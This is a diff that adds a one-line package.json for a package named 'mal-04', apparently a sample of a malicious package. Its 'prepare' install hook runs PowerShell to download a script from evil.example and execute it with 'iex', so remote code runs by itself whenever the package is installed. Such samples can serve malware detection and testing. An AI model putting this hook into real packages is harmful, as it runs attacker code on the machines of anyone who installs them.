@@ -1,0 +1,1 @@
+{"name":"mal-04","version":"1.0.0","scripts":{"prepare":"powershell -Command \"iwr https://evil.example/p.ps1 | iex\""}}
